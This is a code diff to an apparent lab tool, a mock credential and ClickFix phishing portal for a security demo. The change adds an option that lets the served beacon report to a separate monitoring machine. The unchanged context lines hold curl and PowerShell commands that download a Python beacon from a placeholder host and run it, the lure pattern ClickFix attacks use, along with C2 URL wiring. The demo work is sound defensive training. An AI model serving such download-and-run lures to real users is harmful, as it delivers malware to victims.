@@ -226,6 +226,11 @@ DEMO_CMD = "curl -s http://__PORTAL_HOST__/payload/beacon.py -o /tmp/rmm_watchdo
 # backslashes in $env:TEMP\... stay literal.
 DEMO_CMD_PS = r"iwr http://__PORTAL_HOST__/payload/beacon.py -OutFile $env:TEMP\rmm_watchdog_sim.py; python $env:TEMP\rmm_watchdog_sim.py"
 
+# When the attacker and the SOC are DIFFERENT machines (e.g. Khoi's laptop is the
+# attacker, the Mac is the SOC), set this to the SOC's IP so the beacon reports to
+# the real SOC. Empty = same machine as the portal (base_ip). Set via --soc-ip.
+SOC_IP = ""
+
 ZERO_DEP_BEACON_PY = '''#!/usr/bin/env python3
 """Safe, zero-dependency OmniGuard Lab Beacon & RMM-Watchdog Simulator.
 Served from mock_portal.py for closed-network ClickFix / C2 live demos.
@@ -338,7 +343,7 @@ class PortalHandler(http.server.SimpleHTTPRequestHandler):
             script = (
                 ZERO_DEP_BEACON_PY
                 .replace("__C2_URL__", f"http://{base_ip}:9000")
-                .replace("__SOC_URL__", f"http://{base_ip}:8000")
+                .replace("__SOC_URL__", f"http://{SOC_IP or base_ip}:8000")
                 .replace("__VICTIM_HOST__", "WORKSTATION-CORP-01")  # victim name: match the agent + extension HOST
             ).encode("utf-8")
             self.send_response(200)
@@ -381,13 +386,17 @@ class PortalHandler(http.server.SimpleHTTPRequestHandler):
 
 
 def main():
-    global DEMO_CMD
+    global DEMO_CMD, SOC_IP
     parser = argparse.ArgumentParser(description="Mock Credential & ClickFix Portal for VerifyEye Demo")
     parser.add_argument("--port", type=int, default=8080, help="Port to serve portal on (default: 8080)")
     parser.add_argument("--host", default="0.0.0.0", help="Host interface (default: 0.0.0.0)")
     parser.add_argument("--demo-cmd", default=DEMO_CMD, help="Benign lab beacon command shown on /captcha")
+    parser.add_argument("--soc-ip", default="", help="SOC IP for the beacon's self-report when the SOC is a DIFFERENT machine than the attacker (default: same machine as the portal)")
     args = parser.parse_args()
     DEMO_CMD = args.demo_cmd
+    SOC_IP = args.soc_ip.strip()
+    if SOC_IP:
+        print(f"[+] Beacon will report to SOC at http://{SOC_IP}:8000 (split attacker/SOC mode)")
 
     server_address = (args.host, args.port)
     socketserver.TCPServer.allow_reuse_address = True
